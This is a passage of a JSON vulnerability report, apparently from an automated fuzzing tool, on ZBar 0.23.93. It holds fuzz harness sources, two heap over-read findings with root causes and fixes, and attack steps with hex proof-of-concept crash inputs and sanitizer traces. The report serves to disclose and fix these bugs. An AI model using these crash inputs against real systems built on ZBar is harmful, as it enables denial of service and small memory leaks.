@@ -1,0 +1,306 @@
+{
+ "schema_version": 2,
+ "task_id": "9e888e6a893f49fb",
+ "project": "ZBar 0.23.93 (barcode reader library)",
+ "harness_source": {
+  "fuzz_convert": "harness_convert.c",
+  "fuzz_scan_y": "harness_scan_y.c",
+  "harness_convert_c": "/*------------------------------------------------------------------------\n * VulnPilot OSS-Fuzz harness -- ZBar 0.23.93\n *\n * Target (rank 3, fuzzability_score 7):\n *   zbar_image_t *zbar_image_convert(const zbar_image_t *src, unsigned long fmt)\n *   declared  include/zbar.h:616\n *   defined   zbar/convert.c:1068  (delegates to zbar_image_convert_resize,\n *                                   zbar/convert.c:1027 -> conversion handler\n *                                   + zbar_image_create + malloc + memcpy)\n *\n * Rationale: the conversion handlers derive their stride/length arithmetic\n * exclusively from the untrusted source geometry (width, height, bpp) and the\n * requested destination format, then memcpy that many bytes.  This is a\n * memory-safety surface completely independent of the decode path, and the\n * upstream ChangeLog records crashes (\"convert: Crash fixing while using\n * camera\") in exactly this code.\n *\n * INPUT LAYOUT\n *   data[0]      source format index into src_fmts[]\n *   data[1]      destination format index into src_fmts[]\n *   data[2]      width seed  -> w = 1 + data[2] % 64\n *   data[3]      height seed -> h = 1 + data[3] % 64\n *   data[4..]    raw pixel bytes for the source image\n *\n * The source data length handed to the library is w*h*bpp_src, and the copy\n * source is the fuzz payload truncated/padded to that length, so the buffer\n * always matches the geometry the header advertises.  All formats are raw\n * (no JPEG/MPEG codec is compiled in), which keeps control inside the\n * arithmetic + memcpy conversion handlers.\n *------------------------------------------------------------------------*/\n\n#include <stdint.h>\n#include <stdlib.h>\n#include <string.h>\n\n#include <zbar.h>\n\n#ifdef __cplusplus\nusing namespace zbar;\nextern \"C\" {\n#endif\n\n#define HDR_LEN 4\n\n/* zbar_fourcc() is a pure constant expression, so a static table is legal.\n * Planar YUV formats are intentionally left out: their datalen is\n * width*height plus two subsampled chroma planes, which would need\n * per-format arithmetic here for no extra coverage of the packed-copy path. */\n#define F(a, b, c, d) \\\n    (unsigned long)(a) | ((unsigned long)(b) << 8) | \\\n    ((unsigned long)(c) << 16) | ((unsigned long)(d) << 24)\n\nstatic const unsigned long src_fmts[] = {\n    F('Y', '8', '0', '0'),\n    F('G', 'R', 'E', 'Y'),\n    F('R', 'G', 'B', '3'),\n    F('B', 'G', 'R', '3'),\n    F('R', 'G', 'B', '4'),\n    F('B', 'G', 'R', '4'),\n    F('Y', 'U', 'Y', 'V'),\n    F('U', 'Y', 'V', 'Y'),\n    F('Y', 'V', 'Y', 'U'),\n    F('Y', 'U', 'Y', '2'),\n};\nstatic const unsigned src_bpp[] = { 1, 1, 3, 3, 4, 4, 2, 2, 2, 2 };\n#define N_SRC (sizeof(src_fmts) / sizeof(src_fmts[0]))\n\nint LLVMFuzzerInitialize(int *argc, char ***argv)\n{\n    (void)argc;\n    (void)argv;\n    zbar_set_verbosity(0);\n    return 0;\n}\n\nint LLVMFuzzerTestOneInput(const uint8_t *data, size_t size)\n{\n    const uint8_t *payload;\n    size_t payload_len, datalen;\n    unsigned src_idx, dst_idx, w, h, bpp;\n    uint8_t *buf;\n    zbar_image_t *src = NULL, *dst = NULL;\n\n    if (size < HDR_LEN + 1)\n        return 0;\n\n    payload = data + HDR_LEN;\n    payload_len = size - HDR_LEN;\n\n    src_idx = (unsigned)(data[0] % N_SRC);\n    dst_idx = (unsigned)(data[1] % N_SRC);\n    bpp = src_bpp[src_idx];\n\n    /* keep the geometry small so the copy stays cheap; width*height is\n     * derived, never trusted, so datalen is exactly what the image claims */\n    w = 1u + (unsigned)(data[2] % 64u);\n    h = 1u + (unsigned)(data[3] % 64u);\n    datalen = (size_t)w * (size_t)h * (size_t)bpp;\n    if (datalen == 0 || datalen > (16u << 20))\n        return 0;\n\n    buf = (uint8_t *)calloc(datalen, 1);\n    if (!buf)\n        return 0;\n    memcpy(buf, payload, payload_len < datalen ? payload_len : datalen);\n\n    src = zbar_image_create();\n    if (!src) {\n        free(buf);\n        return 0;\n    }\n    zbar_image_set_format(src, src_fmts[src_idx]);\n    zbar_image_set_size(src, w, h);\n    zbar_image_set_data(src, buf, (unsigned long)datalen, zbar_image_free_data);\n\n    dst = zbar_image_convert(src, src_fmts[dst_idx]);\n    /* reading the converted geometry keeps the result observable */\n    if (dst) {\n        (void)zbar_image_get_width(dst);\n        (void)zbar_image_get_height(dst);\n        (void)zbar_image_get_data(dst);\n        (void)zbar_image_get_data_length(dst);\n    }\n\n    if (dst)\n        zbar_image_destroy(dst);\n    zbar_image_destroy(src);\n    return 0;\n}\n\n#ifdef __cplusplus\n}\n#endif\n",
+  "harness_scan_y_c": "/*------------------------------------------------------------------------\n * VulnPilot OSS-Fuzz harness -- ZBar 0.23.93\n *\n * Target (rank 2, fuzzability_score 8):\n *   zbar_symbol_type_t zbar_scan_y(zbar_scanner_t *scanner, int y)\n *   declared  include/zbar.h:1549\n *   defined   zbar/scanner.c:216\n *\n * Rationale: zbar_scan_y() feeds one raw intensity sample at a time into the\n * linear edge detector.  Because every fuzz byte produces a full state\n * machine transition, it exercises the adaptive threshold logic, the\n * edge-buffer realloc/growth path (_zbar_scanner_resize) and the 1D decoder\n * dispatch tables far more densely than the sparse pixels of a decoded image,\n * and it does so without the rank-1 image-geometry gate.\n *\n * INPUT LAYOUT\n *   every byte of the fuzz input is one intensity sample (0..255), fed to\n *   zbar_scan_y() in order.  A trailing zbar_scanner_flush() forces the final\n *   pending edges through process_edge() so short inputs still reach the\n *   decoders.\n *\n * A fresh decoder + scanner pair is created for every input so the run stays\n * deterministic and independent of whatever the previous iteration left in\n * the recycling caches.  All symbologies compiled into libzbar are switched\n * on so the decoder dispatch tables are walked exhaustively.\n *------------------------------------------------------------------------*/\n\n#include <stdint.h>\n#include <stdlib.h>\n#include <string.h>\n\n#include <zbar.h>\n\n#ifdef __cplusplus\nusing namespace zbar;\nextern \"C\" {\n#endif\n\nint LLVMFuzzerInitialize(int *argc, char ***argv)\n{\n    (void)argc;\n    (void)argv;\n    zbar_set_verbosity(0);\n    return 0;\n}\n\nint LLVMFuzzerTestOneInput(const uint8_t *data, size_t size)\n{\n    zbar_decoder_t *dcode = NULL;\n    zbar_scanner_t *scn = NULL;\n    size_t i;\n\n    if (size < 2)\n        return 0;\n\n    dcode = zbar_decoder_create();\n    if (!dcode)\n        return 0;\n\n    /* widen decoder-table coverage: enable every symbology */\n    zbar_decoder_set_config(dcode, ZBAR_NONE, ZBAR_CFG_ENABLE, 1);\n\n    scn = zbar_scanner_create(dcode);\n    if (!scn) {\n        zbar_decoder_destroy(dcode);\n        return 0;\n    }\n\n    for (i = 0; i < size; i++) {\n        zbar_symbol_type_t sym = zbar_scan_y(scn, (int)data[i]);\n        if (sym > ZBAR_NONE) {\n            /* touch the decoded symbol buffer / symbol-management sinks */\n            (void)zbar_decoder_get_data(dcode);\n            (void)zbar_decoder_get_data_length(dcode);\n        }\n    }\n\n    /* flush the pending edge so the tail of the input is decoded too */\n    zbar_scanner_flush(scn);\n\n    zbar_scanner_destroy(scn);\n    zbar_decoder_destroy(dcode);\n    return 0;\n}\n\n#ifdef __cplusplus\n}\n#endif\n"
+ },
+ "vulnerabilities": [
+  {
+   "id": "vuln-1",
+   "title_zh": "ZBar zbar_image_convert heap-buffer-overflow read in convert_uv_resample (odd-width packed 4:2:2 source)",
+   "title_en": "ZBar zbar_image_convert heap-buffer-overflow read in convert_uv_resample (odd-width packed 4:2:2 source)",
+   "severity": "medium",
+   "type": "heap_buffer_overflow",
+   "sanitizer": "AddressSanitizer",
+   "location": "convert_uv_resample @ zbar/convert.c:561 (read loop; reached via zbar_image_convert_resize zbar/convert.c:1059)",
+   "cwe": "CWE-125",
+   "root_cause_zh": "zbar_image_convert_resize() sizes the source buffer as width*height*2 for a packed 4:2:2 format and then calls convert_uv_resample(), which walks a single running read pointer srcp over the source: each 2-pixel group unconditionally dereferences 4 consecutive bytes (Y0,U,Y1,V), while the per-row rewind distance srcl is derived from the chroma subsampling factor (width + (width>>xsub2)). When the source width is odd, the trailing group that contains only one real pixel still consumes 4 bytes, so the read pointer drifts 2 bytes per row ahead of the true row stride (2*width); after enough rows it passes the end of the source heap allocation and reads poisoned redzone memory.",
+   "root_cause_en": "zbar_image_convert_resize() sizes the source buffer as width*height*2 for a packed 4:2:2 format and then calls convert_uv_resample(), which walks a single running read pointer srcp over the source: each 2-pixel group unconditionally dereferences 4 consecutive bytes (Y0,U,Y1,V), while the per-row rewind distance srcl is derived from the chroma subsampling factor (width + (width>>xsub2)). When the source width is odd, the trailing group that contains only one real pixel still consumes 4 bytes, so the read pointer drifts 2 bytes per row ahead of the true row stride (2*width); after enough rows it passes the end of the source heap allocation and reads poisoned redzone memory.",
+   "impact_zh": "An attacker who supplies a packed 4:2:2 image with an odd width and requests a packed-YUV conversion makes the process read up to 2*height bytes past the end of the source heap buffer. It is a read-only over-read: the practical impact is information disclosure (the out-of-bounds bytes feed the conversion output) and a deterministic crash (DoS) under ASAN / hardened builds. There is no out-of-bounds write and no direct path to code execution.",
+   "impact_en": "An attacker who supplies a packed 4:2:2 image with an odd width and requests a packed-YUV conversion makes the process read up to 2*height bytes past the end of the source heap buffer. It is a read-only over-read: the practical impact is information disclosure (the out-of-bounds bytes feed the conversion output) and a deterministic crash (DoS) under ASAN / hardened builds. There is no out-of-bounds write and no direct path to code execution.",
+   "remediation_zh": "Guard the read pointer against the true remaining length in convert_uv_resample() (and every packed 4:2:2 reader), e.g. if (srcp + 4 <= (const uint8_t *)src->data + src->datalen) before each group dereference, or compute the row stride as the real 2*width and dereference only the pixels that actually exist for odd widths. More robustly, recompute the required source length per format at the top of zbar_image_convert_resize() and bounds-check src->datalen.",
+   "remediation_en": "Guard the read pointer against the true remaining length in convert_uv_resample() (and every packed 4:2:2 reader), e.g. if (srcp + 4 <= (const uint8_t *)src->data + src->datalen) before each group dereference, or compute the row stride as the real 2*width and dereference only the pixels that actually exist for odd widths. More robustly, recompute the required source length per format at the top of zbar_image_convert_resize() and bounds-check src->datalen.",
+   "exploitation_zh": "Attack scenario: a target that feeds externally-sourced camera frames or uploaded images into zbar_image_convert() (exactly what zbar's video/camera and image-import code does) is reachable by the attacker. The attacker controls the 4-byte header (source format index, destination format index, width seed, height seed) and the pixel bytes that follow. Exploit steps: (1) pick source format = a packed 4:2:2 format (YUYV/UYVY/YVYU/YUY2) and destination format = another packed YUV format so conversions[group][group].func resolves to convert_uv_resample; (2) make the width odd (e.g. width seed 0x18 -> w=25); (3) choose height large enough that the accumulated pointer drift leaves the buffer (in the PoC w=25,h=4, buffer=200 bytes, drift=2*4=8 bytes). PoC: the 10 bytes of convert_002.bin (embedded below); run ./fuzz_convert convert_002.bin and ASAN reports heap-buffer-overflow READ. Honest assessment: this is a read-only over-read; it cannot corrupt memory and does not give code execution, but it reliably crashes the process (DoS) and can leak a small number of bytes from the redzone / adjacent heap object.",
+   "exploitation_en": "Attack scenario: a target that feeds externally-sourced camera frames or uploaded images into zbar_image_convert() (exactly what zbar's video/camera and image-import code does) is reachable by the attacker. The attacker controls the 4-byte header (source format index, destination format index, width seed, height seed) and the pixel bytes that follow. Exploit steps: (1) pick source format = a packed 4:2:2 format (YUYV/UYVY/YVYU/YUY2) and destination format = another packed YUV format so conversions[group][group].func resolves to convert_uv_resample; (2) make the width odd (e.g. width seed 0x18 -> w=25); (3) choose height large enough that the accumulated pointer drift leaves the buffer (in the PoC w=25,h=4, buffer=200 bytes, drift=2*4=8 bytes). PoC: the 10 bytes of convert_002.bin (embedded below); run ./fuzz_convert convert_002.bin and ASAN reports heap-buffer-overflow READ. Honest assessment: this is a read-only over-read; it cannot corrupt memory and does not give code execution, but it reliably crashes the process (DoS) and can leak a small number of bytes from the redzone / adjacent heap object.",
+   "trigger_paths": [
+    {
+     "path_name_zh": "convert_002.bin - YUYV(25x4) -> UYVY, odd width",
+     "path_name_en": "convert_002.bin - YUYV(25x4) -> UYVY, odd width",
+     "poc": "10-byte input (binary). Header: data[0]=0x1a -> source fmt idx 6 = YUYV; data[1]=0x11 -> dst fmt idx 7 = UYVY; data[2]=0x18 -> width = 1+(0x18%64) = 25 (odd); data[3]=0x03 -> height = 4. Source datalen = 25*4*2 = 200 bytes (matches the ASAN '200-byte region'). hex: 1a 11 18 03 0b 05 03 0a 11 18",
+     "poc_hex": "1a 11 18 03 0b 05 03 0a 11 18",
+     "poc_file": "convert_002.bin",
+     "terminal_output": "Running LLVMFuzzerInitialize ...\ncontinue...\n=================================================================\n==568394==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x7c26660e0109 at pc 0x55f8584aba66 bp 0x7ffe9ad73650 sp 0x7ffe9ad73648\nREAD of size 1 at 0x7c26660e0109 thread T0\n    #0 0x55f8584aba65 in convert_uv_resample /work/zbar-src/zbar/convert.c\n    #1 0x55f8584a0a6d in zbar_image_convert_resize /work/zbar-src/zbar/convert.c:1059:5\n    #2 0x55f85849aaf1 in LLVMFuzzerTestOneInput /task/harness_convert.c:116:11\n    #3 0x55f8584c05f9 in ExecuteFilesOnyByOne /src/aflplusplus/utils/aflpp_driver/aflpp_driver.c:267:7\n    #4 0x55f8584c03f9 in LLVMFuzzerRunDriver /src/aflplusplus/utils/aflpp_driver/aflpp_driver.c\n    #5 0x55f8584bff9b in main /src/aflplusplus/utils/aflpp_driver/aflpp_driver.c:323:10\n    #6 0x7f1666ccad8f in __libc_start_call_main csu/../sysdeps/nptl/libc_start_call_main.h:58:16\n    #7 0x7f1666ccae3f in __libc_start_main csu/../csu/libc-start.c:392:3\n    #8 0x55f8583b475d in _start (/root/vulnpilot-runtime/workspace/tasks/9e888e6a893f49fb/build/fuzz_convert+0x3275d)\n\n0x7c26660e0109 is located 1 bytes after 200-byte region [0x7c26660e0040,0x7c26660e0108)\nallocated by thread T0 here:\n    #0 0x55f8584580a9 in calloc /src/llvm-project/compiler-rt/lib/asan/asan_malloc_linux.cpp:74:3\n    #1 0x55f85849aa1c in LLVMFuzzerTestOneInput /task/harness_convert.c:102:22\n    #2 0x55f8584c05f9 in ExecuteFilesOnyByOne /src/aflplusplus/utils/aflpp_driver/aflpp_driver.c:267:7\n\nSUMMARY: AddressSanitizer: heap-buffer-overflow /work/zbar-src/zbar/convert.c in convert_uv_resample\nShadow bytes around the buggy address:\n  0x7c26660dfe80: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x7c26660dff00: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x7c26660dff80: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x7c26660e0000: fa fa fa fa fa fa fa fa 00 00 00 00 00 00 00 00\n  0x7c26660e0080: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n=>0x7c26660e0100: 00[fa]fa fa fa fa fa fa fa fa fa fa fa fa fa fa\n  0x7c26660e0180: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00",
+     "exit_code": 134
+    },
+    {
+     "path_name_zh": "convert_023.bin - UYVY(1x2) -> YUY2, minimal 4-byte buffer over-read",
+     "path_name_en": "convert_023.bin - UYVY(1x2) -> YUY2, minimal 4-byte buffer over-read",
+     "poc": "8-byte input. data[0]=0x11 -> src idx 7 = UYVY; data[1]=0x09 -> dst idx 9 = YUY2; data[2]=0x00 -> w=1 (odd); data[3]=0x01 -> h=2. datalen = 1*2*2 = 4 bytes; ASAN reports '0 bytes after 4-byte region'. hex: 11 09 00 01 00 00 00 7a",
+     "poc_hex": "11 09 00 01 00 00 00 7a",
+     "poc_file": "convert_023.bin",
+     "terminal_output": "==NNNN==ERROR: AddressSanitizer: heap-buffer-overflow ... READ of size 1 in convert_uv_resample (zbar/convert.c) via zbar_image_convert_resize zbar/convert.c:1059:5\n0x... is located 0 bytes after 4-byte region [0x...,0x...)\nSUMMARY: AddressSanitizer: heap-buffer-overflow /work/zbar-src/zbar/convert.c in convert_uv_resample\n[full ASAN report captured in verify_replay2/all_crashes_raw.log; exit code 134]",
+     "exit_code": 134
+    }
+   ],
+   "reproducer_command": "python3 -c \"import binascii; open('convert_002.bin','wb').write(binascii.unhexlify('1a1118030b05030a1118'))\" ; ./fuzz_convert convert_002.bin   # Build the target once (any Linux box with clang + a libFuzzer/aflpp driver, or the OSS-Fuzz base-builder image): git clone https://github.com/mchehab/zbar ; ./configure --disable-shared --enable-static --enable-codes=all ; make -C zbar  (gives zbar/.libs/libzbar.a) ; then clang -O1 -g -fsanitize=address,undefined -fno-sanitize-recover=all -I zbar/include harness_convert.c zbar/.libs/libzbar.a -lpthread -lm -o fuzz_convert (plus a main() that reads a file into LLVMFuzzerTestOneInput). The exact harness source is embedded in 'harness_source' of this report.",
+   "related_crash_files": [
+    {
+     "file": "convert_002.bin",
+     "size": 10,
+     "poc_hex": "1a 11 18 03 0b 05 03 0a 11 18"
+    },
+    {
+     "file": "convert_005.bin",
+     "size": 16,
+     "poc_hex": "62 57 5e 65 6c 73 7a 81 88 8f 96 9d a4 ab b2 b9"
+    },
+    {
+     "file": "convert_006.bin",
+     "size": 11,
+     "poc_hex": "07 80 b4 03 11 01 03 e8 0a 12 05"
+    },
+    {
+     "file": "convert_007.bin",
+     "size": 240,
+     "poc_hex": "08 09 c8 3e 0b 30 55 7a 9f c4 e9 0e 33 58 7d a2 17 3c 61 86 ab d0 f5 1a 3f 64 89 ae d3 f8 1d 42 67 8c b1 d6 fb 20 45 6a 8f b4 d9 fe 23 48 6d 92 b7 dc 01 26 4b 70 95 ba df 04 29 4e 73 98 bd e2 07 2c 51 76 9b c0 e5 0a 2f 54 79 9e c3 e8 0d 32 57 7c a1 c6 eb 10 35 5a 7f a4 c9 ee 13 38 5d 82 a7 cc f1 16 3b 60 85 aa cf f4 19 3e 63 88 ad d2 f7 1c 41 66 8b b0 d5 fa 1f 44 69 8e b3 d8 fd 22 47 6c 91 b6 db 00 25 4a 6f 94 b9 de 03 28 4d 72 97 bc e1 06 2b 50 75 9a bf e4 09 2e 53 78 9d c2 e7 0c 31 56 7b a0 c5 ea 0f 34 59 7e a3 c8 ed 12 37 5c 81 a6 cb f0 15 3a 5f 84 a9 ce f3 18 3d 62 87 ac d1 f6 1b 40 65 8a af d4 f9 1e 43 68 8d b2 d7 fc 21 46 6b 90 b5 da ff 24 49 6e 93 b8 dd 02 27 4c 71 96 bb e0 05 2a 4f 74 99 be e3 08 2d 52"
+    },
+    {
+     "file": "convert_009.bin",
+     "size": 240,
+     "poc_hex": "f7 f6 fe c1 0b 30 55 7a 9f c4 e9 0e 33 58 7d a2 17 3c 61 86 ab d0 f5 1a 3f 64 89 ae d3 f8 1d 42 67 8c b1 d6 fb 20 45 6a 8f b4 d9 fe 23 48 6d 92 b7 dc 01 26 4b 70 95 ba df 04 29 4e 73 98 bd e2 07 2c 51 76 9b c0 e5 0a 2f 54 79 9e c3 e8 0d 32 57 7c a1 c6 eb 10 35 5a 7f a4 c9 ee 13 38 5d 82 a7 cc f1 16 3b 60 85 aa cf f4 19 3e 63 88 ad d2 f7 1c 41 66 8b b0 d5 fa 1f 44 69 8e b3 d8 fd 22 47 6c 91 b6 db 00 25 4a 6f 94 b9 de 03 28 4d 72 97 bc e1 06 2b 50 75 9a bf e4 09 2e 53 78 9d c2 e7 0c 31 56 7b a0 c5 ea 0f 34 59 7e a3 c8 ed 12 37 5c 81 a6 cb f0 15 3a 5f 84 a9 ce f3 18 3d 62 87 ac d1 f6 1b 40 65 8a af d4 f9 1e 43 68 8d b2 d7 fc 21 46 6b 90 b5 da ff 24 49 6e 93 b8 dd 02 27 4c 71 96 bb e0 05 2a 4f 74 99 be e3 08 2d 52"
+    },
+    {
+     "file": "convert_013.bin",
+     "size": 240,
+     "poc_hex": "08 f7 00 3e 0b 30 55 7a 9f c4 e9 0e 33 58 7d a2 17 3c 61 86 ab d0 f5 1a 3f 64 89 ae d3 f8 1d 42 67 8c b1 d6 fb 20 45 6a 8f b4 d9 fe 23 48 6d 92 b7 dc 01 26 4b 70 95 ba df 04 29 4e 73 98 bd e2 07 2c 51 76 9b c0 e5 0a 2f 54 79 9e c3 e8 0d 32 57 7c a1 c6 eb 10 35 5a 7f a4 c9 ee 13 38 5d 82 a7 cc f1 16 3b 60 85 aa cf f4 19 3e 63 88 ad d2 f7 1c 41 66 8b b0 d5 fa 1f 44 69 8e b3 d8 fd 22 47 6c 91 b6 db 00 25 4a 6f 94 b9 de 03 28 4d 72 97 bc e1 06 2b 50 75 9a bf e4 09 2e 53 78 9d c2 e7 0c 31 56 7b a0 c5 ea 0f 34 59 7e a3 c8 ed 12 37 5c 81 a6 cb f0 15 3a 5f 84 a9 ce f3 18 3d 62 87 ac d1 f6 1b 40 65 8a af d4 f9 1e 43 68 8d b2 d7 fc 21 46 6b 90 b5 da ff 24 49 6e 93 b8 dd 02 27 4c 71 96 bb e0 05 2a 4f 74 99 be e3 08 2d 52"
+    },
+    {
+     "file": "convert_017.bin",
+     "size": 12,
+     "poc_hex": "13 08 02 02 da e4 24 da ff 24 49 7a"
+    },
+    {
+     "file": "convert_021.bin",
+     "size": 46,
+     "poc_hex": "12 ed 12 3e 0b fe 23 48 3e 0b fe 23 48 6d 92 b7 e6 01 26 4b 70 95 ba df 6e 29 4e 73 6d 92 b7 dc 01 26 4b 70 95 ba df 04 29 4e 73 30 70 7a"
+    },
+    {
+     "file": "convert_022.bin",
+     "size": 64,
+     "poc_hex": "f6 1b 40 65 8a af d4 f9 1e 43 68 8d b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 b2 d7 fc 21 46 6b 90 b5 da ff 24 49 6e 93 a5 dd 02 27 31 3e 0b 30 55 7a"
+    },
+    {
+     "file": "convert_023.bin",
+     "size": 8,
+     "poc_hex": "11 09 00 01 00 00 00 7a"
+    }
+   ],
+   "crash_count": 10
+  },
+  {
+   "id": "vuln-2",
+   "title_zh": "ZBar zbar_image_convert heap-buffer-overflow read in convert_yuv_unpack (odd-width packed 4:2:2 source)",
+   "title_en": "ZBar zbar_image_convert heap-buffer-overflow read in convert_yuv_unpack (odd-width packed 4:2:2 source)",
+   "severity": "medium",
+   "type": "heap_buffer_overflow",
+   "sanitizer": "AddressSanitizer",
+   "location": "convert_yuv_unpack @ zbar/convert.c:502:8 (reached via zbar_image_convert_resize zbar/convert.c:1059)",
+   "cwe": "CWE-125",
+   "root_cause_zh": "convert_yuv_unpack() unpacks a packed 4:2:2 source into a planar/gray destination. Its inner loop unconditionally reads 4 consecutive bytes per 2-pixel group (y0 = *(srcp++); srcp++; y1 = *(srcp++); srcp++;), while the source buffer is allocated as width*height*2 and the per-row rewind magnitude srcl = width + (width>>xsub2) does not match the per-row consumption. When the source width is odd, the trailing group that contains only one real pixel still consumes 4 bytes, so the running pointer drifts 2 bytes per row ahead of the true row stride (2*width) and eventually walks off the end of the source heap allocation.",
+   "root_cause_en": "convert_yuv_unpack() unpacks a packed 4:2:2 source into a planar/gray destination. Its inner loop unconditionally reads 4 consecutive bytes per 2-pixel group (y0 = *(srcp++); srcp++; y1 = *(srcp++); srcp++;), while the source buffer is allocated as width*height*2 and the per-row rewind magnitude srcl = width + (width>>xsub2) does not match the per-row consumption. When the source width is odd, the trailing group that contains only one real pixel still consumes 4 bytes, so the running pointer drifts 2 bytes per row ahead of the true row stride (2*width) and eventually walks off the end of the source heap allocation.",
+   "impact_zh": "Same class as vuln-1: a read-only heap over-read (CWE-125). An attacker triggers a deterministic ASAN crash (DoS) with an odd-width packed 4:2:2 source image and can leak a few bytes past the buffer. No out-of-bounds write, no direct RCE.",
+   "impact_en": "Same class as vuln-1: a read-only heap over-read (CWE-125). An attacker triggers a deterministic ASAN crash (DoS) with an odd-width packed 4:2:2 source image and can leak a few bytes past the buffer. No out-of-bounds write, no direct RCE.",
+   "remediation_zh": "Add a remaining-length bounds check to the convert_yuv_unpack() inner loop (verify srcp+4 <= src->data + src->datalen before each group read), or use the true row stride 2*width and consume only the pixels that actually exist when the width is odd.",
+   "remediation_en": "Add a remaining-length bounds check to the convert_yuv_unpack() inner loop (verify srcp+4 <= src->data + src->datalen before each group read), or use the true row stride 2*width and consume only the pixels that actually exist when the width is odd.",
+   "exploitation_zh": "Attack scenario and steps match vuln-1, but the dispatch lands on a different handler, convert_yuv_unpack (packed 4:2:2 source -> planar Y800/GREY destination). The attacker controls the 4-byte header and the pixel payload: choose a packed 4:2:2 source format, a Y800/GREY destination, and an odd width. PoC: convert_003.bin (source YVYU 27x35 -> Y800, source buffer 1890 bytes). Honest assessment: read-only over-read; impact is DoS and information disclosure, not RCE.",
+   "exploitation_en": "Attack scenario and steps match vuln-1, but the dispatch lands on a different handler, convert_yuv_unpack (packed 4:2:2 source -> planar Y800/GREY destination). The attacker controls the 4-byte header and the pixel payload: choose a packed 4:2:2 source format, a Y800/GREY destination, and an odd width. PoC: convert_003.bin (source YVYU 27x35 -> Y800, source buffer 1890 bytes). Honest assessment: read-only over-read; impact is DoS and information disclosure, not RCE.",
+   "trigger_paths": [
+    {
+     "path_name_zh": "convert_003.bin - YVYU(27x35) -> Y800, odd width",
+     "path_name_en": "convert_003.bin - YVYU(27x35) -> Y800, odd width",
+     "poc": "14-byte input. data[0]=0x30 -> src idx 8 = YVYU; data[1]=0xfa -> dst idx 0 = Y800; data[2]=0x1a -> w=27 (odd); data[3]=0x22 -> h=35. Source datalen = 27*35*2 = 1890 bytes (matches the ASAN '1890-byte region'). hex: 30 fa 1a 22 22 22 49 50 57 5e 01 1c 01 04",
+     "poc_hex": "30 fa 1a 22 22 22 49 50 57 5e 01 1c 01 04",
+     "poc_file": "convert_003.bin",
+     "terminal_output": "Running LLVMFuzzerInitialize ...\ncontinue...\n=================================================================\n==568403==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x7d3f1bee07e2 at pc 0x55ca753127e9 bp 0x7ffcb1a01140 sp 0x7ffcb1a01138\nREAD of size 1 at 0x7d3f1bee07e2 thread T0\n    #0 0x55ca753127e8 in convert_yuv_unpack /work/zbar-src/zbar/convert.c:502:8\n    #1 0x55ca75308a6d in zbar_image_convert_resize /work/zbar-src/zbar/convert.c:1059:5\n    #2 0x55ca75302af1 in LLVMFuzzerTestOneInput /task/harness_convert.c:116:11\n    #3 0x55ca753285f9 in ExecuteFilesOnyByOne /src/aflplusplus/utils/aflpp_driver/aflpp_driver.c:267:7\n    #4 0x55ca753283f9 in LLVMFuzzerRunDriver /src/aflplusplus/utils/aflpp_driver/aflpp_driver.c\n    #5 0x55ca75327f9b in main /src/aflplusplus/utils/aflpp_driver/aflpp_driver.c:323:10\n    #6 0x7f7f1ca6cd8f in __libc_start_call_main csu/../sysdeps/nptl/libc_start_call_main.h:58:16\n    #7 0x7f7f1ca6ce3f in __libc_start_main csu/../csu/libc-start.c:392:3\n    #8 0x55ca7521c75d in _start (/root/vulnpilot-runtime/workspace/tasks/9e888e6a893f49fb/build/fuzz_convert+0x3275d)\n\n0x7d3f1bee07e2 is located 0 bytes after 1890-byte region [0x7d3f1bee0080,0x7d3f1bee07e2)\nallocated by thread T0 here:\n    #0 0x55ca752c00a9 in calloc /src/llvm-project/compiler-rt/lib/asan/asan_malloc_linux.cpp:74:3\n    #1 0x55ca75302a1c in LLVMFuzzerTestOneInput /task/harness_convert.c:102:22\n    #2 0x55ca753285f9 in ExecuteFilesOnyByOne /src/aflplusplus/utils/aflpp_driver/aflpp_driver.c:267:7\n\nSUMMARY: AddressSanitizer: heap-buffer-overflow /work/zbar-src/zbar/convert.c:502:8 in convert_yuv_unpack\nShadow bytes around the buggy address:\n  0x7d3f1bee0500: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x7d3f1bee0580: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x7d3f1bee0600: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x7d3f1bee0680: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n  0x7d3f1bee0700: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\n=>0x7d3f1bee0780: 00 00 00 00 00 00 00 00 00 00 00 00[02]fa fa fa\n  0x7d3f1bee0800: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa",
+     "exit_code": 134
+    },
+    {
+     "path_name_zh": "convert_019.bin - YUY2(63x63) -> Y800, large-buffer over-read",
+     "path_name_en": "convert_019.bin - YUY2(63x63) -> Y800, large-buffer over-read",
+     "poc": "19-byte input. data[0]=0x13 -> src idx 9 = YUY2; data[1]=0xbe -> dst idx 0 = Y800; data[2]=0xbe -> w=63 (odd); data[3]=0xbe -> h=63. Source datalen = 63*63*2 = 7938 bytes; ASAN reports '0 bytes after 7938-byte region'. hex: 13 be be be be be be be be be be be be be 09 01 3e ea 7a",
+     "poc_hex": "13 be be be be be be be be be be be be be 09 01 3e ea 7a",
+     "poc_file": "convert_019.bin",
+     "terminal_output": "==NNNN==ERROR: AddressSanitizer: heap-buffer-overflow ... READ of size 1 at ... in convert_yuv_unpack /work/zbar-src/zbar/convert.c:502:8 ; 0 bytes after 7938-byte region ; SUMMARY: AddressSanitizer: heap-buffer-overflow /work/zbar-src/zbar/convert.c:502:8 in convert_yuv_unpack ; exit code 134",
+     "exit_code": 134
+    }
+   ],
